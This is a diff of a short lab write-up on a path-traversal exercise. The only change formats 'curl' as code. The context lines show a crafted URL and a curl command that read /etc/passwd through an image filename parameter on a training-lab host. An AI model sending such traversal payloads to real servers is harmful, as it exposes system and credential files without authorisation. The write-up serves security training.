@@ -22,7 +22,7 @@
 - When using the browswer to get the contents of the crafted url<br>
   `https://uuid.web-security-academy.net/image?filename=../../../etc/passwd`<br>
   we get `The image <url> cannot be displayed, because it contains errors.<br>
-  When using curl to view we got the contents thus pass the lab.
+  When using `curl` to view we got the contents thus pass the lab.
     ```bash
     curl "https://uuid.web-security-academy.net/image?filename=../../../etc/passwd"
     ```
